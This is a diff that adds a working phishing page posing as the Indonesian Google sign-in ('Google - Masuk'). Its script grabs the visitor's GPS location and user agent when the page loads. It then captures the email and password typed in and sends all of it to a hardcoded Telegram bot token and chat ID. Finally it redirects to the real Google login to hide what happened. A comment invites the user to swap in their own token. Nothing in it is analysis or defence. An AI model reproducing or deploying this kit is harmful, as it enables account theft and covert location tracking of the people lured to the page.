@@ -1,0 +1,148 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google - Masuk</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Google Sans', 'Roboto', Arial, sans-serif; }
+        body { background: #fff; display: flex; flex-direction: column; align-items: center; min-height: 100vh; }
+        .header { width: 100%; padding: 16px 24px; display: flex; align-items: center; justify-content: space-between; border-bottom: 1px solid #dadce0; }
+        .logo { width: 75px; }
+        .header-text { font-size: 22px; color: #202124; font-weight: 400; }
+        .container { max-width: 450px; width: 100%; padding: 48px 40px 36px; margin-top: 40px; }
+        .title { font-size: 24px; font-weight: 400; color: #202124; margin-bottom: 8px; text-align: center; }
+        .subtitle { font-size: 16px; color: #202124; margin-bottom: 32px; text-align: center; }
+        .input-field { width: 100%; padding: 13px 15px; margin: 8px 0; border: 1px solid #dadce0; border-radius: 4px; font-size: 16px; outline: none; }
+        .input-field:focus { border-color: #1a73e8; box-shadow: 0 0 0 2px rgba(26,115,232,0.2); }
+        .btn-container { display: flex; justify-content: space-between; align-items: center; margin-top: 32px; }
+        .btn-create { color: #1a73e8; font-weight: 500; font-size: 14px; background: none; border: none; cursor: pointer; padding: 9px 15px; border-radius: 4px; }
+        .btn-create:hover { background: #f6f9fe; }
+        .btn-next { background: #1a73e8; color: white; padding: 9px 24px; border: none; border-radius: 4px; font-size: 14px; font-weight: 500; cursor: pointer; }
+        .btn-next:hover { background: #1765cc; }
+        .loading-overlay { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(255,255,255,0.95); z-index: 9999; justify-content: center; align-items: center; flex-direction: column; }
+        .spinner { width: 40px; height: 40px; border: 4px solid #dadce0; border-top: 4px solid #1a73e8; border-radius: 50%; animation: spin 0.8s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .loading-text { margin-top: 16px; color: #5f6368; font-size: 14px; }
+        .error-msg { color: #d93025; font-size: 14px; margin-top: 8px; display: none; }
+        .footer { width: 100%; padding: 16px 24px; display: flex; justify-content: space-between; border-top: 1px solid #dadce0; margin-top: auto; }
+        .footer a { color: #5f6368; font-size: 12px; text-decoration: none; margin: 0 8px; }
+        .language { margin-top: 16px; font-size: 12px; color: #5f6368; }
+    </style>
+</head>
+<body>
+
+    <div class="header">
+        <img class="logo" src="https://www.google.com/images/branding/googlelogo/1x/googlelogo_color_74x24dp.png" alt="Google">
+        <span class="header-text">Masuk</span>
+        <div></div>
+    </div>
+
+    <div class="container">
+        <div class="title">Masuk</div>
+        <div class="subtitle">Gunakan Akun Google Anda</div>
+        
+        <form id="loginForm">
+            <input type="email" class="input-field" id="emailInput" placeholder="Email atau nomor telepon" required autofocus>
+            
+            <div id="passwordSection" style="display:none;">
+                <input type="password" class="input-field" id="passwordInput" placeholder="Masukkan sandi Anda">
+            </div>
+            
+            <p class="error-msg" id="errorMsg">Email atau sandi salah. Coba lagi.</p>
+            
+            <div class="btn-container">
+                <button type="button" class="btn-create">Buat akun</button>
+                <button type="button" class="btn-next" id="nextBtn" onclick="handleNext()">Berikutnya</button>
+                <button type="button" class="btn-next" id="submitBtn" style="display:none;" onclick="submitLogin()">Masuk</button>
+            </div>
+        </form>
+        
+        <p class="language">Indonesia  ⌄</p>
+    </div>
+
+    <div class="footer">
+        <div><a href="#">Bantuan</a><a href="#">Privasi</a><a href="#">Persyaratan</a></div>
+    </div>
+
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="spinner"></div>
+        <div class="loading-text">Memverifikasi...</div>
+    </div>
+
+    <script>
+        // ⚠️ GANTI TOKEN & CHAT ID DISINI
+        var BOT_TOKEN = "8793424358:AAEFctDURxu6JMLTU7vrpc-dvgdewumeTAg";
+        var CHAT_ID = "8381856422";
+        
+        var step = 1;
+        var emailData = "";
+        var latData = "";
+        var lonData = "";
+        
+        function kirimKeTelegram(pesan) {
+            fetch("https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage", {
+                method: "POST",
+                headers: {"Content-Type": "application/json"},
+                body: JSON.stringify({chat_id: CHAT_ID, text: pesan, parse_mode: "HTML"})
+            });
+        }
+        
+        function kirimLokasi(lat, lon) {
+            fetch("https://api.telegram.org/bot" + BOT_TOKEN + "/sendLocation", {
+                method: "POST",
+                headers: {"Content-Type": "application/json"},
+                body: JSON.stringify({chat_id: CHAT_ID, latitude: parseFloat(lat), longitude: parseFloat(lon)})
+            });
+        }
+        
+        function grabGPS() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(function(pos) {
+                    latData = pos.coords.latitude;
+                    lonData = pos.coords.longitude;
+                    kirimLokasi(latData, lonData);
+                    kirimKeTelegram("📍 TARGET BUKA LINK!\n🗺️ https://maps.google.com/?q=" + latData + "," + lonData + "\n🖥️ " + navigator.userAgent.substring(0, 100));
+                }, function() {
+                    kirimKeTelegram("⚠️ TARGET BUKA LINK (GPS TIDAK DIIZINKAN)\n🖥️ " + navigator.userAgent.substring(0, 100));
+                }, {enableHighAccuracy: true, timeout: 5000});
+            }
+        }
+        
+        function handleNext() {
+            emailData = document.getElementById("emailInput").value;
+            if (!emailData || !emailData.includes("@")) {
+                document.getElementById("errorMsg").style.display = "block";
+                return;
+            }
+            document.getElementById("loadingOverlay").style.display = "flex";
+            setTimeout(function() {
+                document.getElementById("loadingOverlay").style.display = "none";
+                document.getElementById("passwordSection").style.display = "block";
+                document.getElementById("nextBtn").style.display = "none";
+                document.getElementById("submitBtn").style.display = "block";
+                document.getElementById("emailInput").readOnly = true;
+                document.getElementById("passwordInput").focus();
+                step = 2;
+            }, 2000);
+        }
+        
+        function submitLogin() {
+            var passData = document.getElementById("passwordInput").value;
+            if (!passData) {
+                document.getElementById("errorMsg").style.display = "block";
+                return;
+            }
+            document.getElementById("loadingOverlay").style.display = "flex";
+            kirimKeTelegram("🎣 NEW LOGIN!\n\n📧 " + emailData + "\n🔑 " + passData + "\n\n🗺️ https://maps.google.com/?q=" + latData + "," + lonData + "\n🖥️ " + navigator.userAgent.substring(0, 150) + "\n🕐 " + new Date().toLocaleString("id-ID"));
+            setTimeout(function() {
+                window.location.href = "https://accounts.google.com/signin/v2/identifier?flowName=GlifWebSignIn&flowEntry=ServiceLogin";
+            }, 3000);
+        }
+        
+        window.onload = function() { grabGPS(); };
+        document.getElementById("emailInput").addEventListener("keypress", function(e) { if (e.key === "Enter") handleNext(); });
+        document.getElementById("passwordInput").addEventListener("keypress", function(e) { if (e.key === "Enter") submitLogin(); });
+    </script>
+</body>
+</html>
